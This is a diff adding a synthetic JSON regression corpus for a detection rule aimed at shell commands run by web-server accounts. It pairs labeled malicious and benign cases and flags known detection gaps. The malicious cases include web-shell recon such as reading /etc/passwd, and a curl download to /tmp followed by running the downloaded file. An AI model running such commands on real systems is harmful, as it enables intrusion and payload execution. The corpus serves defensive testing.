@@ -1,0 +1,333 @@
+{
+ "rule": "SX-019",
+ "description": "Synthetic labeled cases. A regression corpus, not a real-world evaluation.",
+ "cases": [
+  {
+   "id": "SX-019-m01",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "web shell id",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "id"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m02",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "web shell recon",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "cd /var/www; uname -a; cat /etc/passwd"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m03",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "direct whoami",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "whoami"
+     ],
+     "user": "www-data"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m04",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "interactive shell",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "bash",
+      "-i"
+     ],
+     "user": "www-data"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m05",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "bare shell",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m06",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "download tool",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "curl http://198.51.100.7/a -o /tmp/a"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m07",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "run from tmp",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "/tmp/a"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m08",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "inline python",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "python3",
+      "-c",
+      "import os"
+     ],
+     "user": "www-data"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-m09",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "tomcat account",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "bash",
+      "-c",
+      "whoami"
+     ],
+     "user": "tomcat"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-g01",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "command that looks ordinary",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "ls -la /var/www"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-019-g02",
+   "rule": "SX-019",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "web app running under its own account",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "id"
+     ],
+     "user": "appsvc"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-019-b01",
+   "rule": "SX-019",
+   "label": "benign",
+   "synthetic": true,
+   "note": "image conversion",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "convert /tmp/upload.png /var/www/t/a.jpg"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-b02",
+   "rule": "SX-019",
+   "label": "benign",
+   "synthetic": true,
+   "note": "scheduled php task",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "php /var/www/app/artisan schedule:run"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-b03",
+   "rule": "SX-019",
+   "label": "benign",
+   "synthetic": true,
+   "note": "sendmail",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "/usr/sbin/sendmail -t -i"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-b04",
+   "rule": "SX-019",
+   "label": "benign",
+   "synthetic": true,
+   "note": "script file",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "/var/www/app/rotate.sh"
+     ],
+     "user": "www-data",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-b05",
+   "rule": "SX-019",
+   "label": "benign",
+   "synthetic": true,
+   "note": "admin id",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "id"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-b06",
+   "rule": "SX-019",
+   "label": "benign",
+   "synthetic": true,
+   "note": "admin interactive shell",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "bash",
+      "-i"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-019-b07",
+   "rule": "SX-019",
+   "label": "benign",
+   "synthetic": true,
+   "note": "web account file copy",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "cp",
+      "a",
+      "b"
+     ],
+     "user": "www-data"
+    }
+   ]
+  }
+ ]
+}
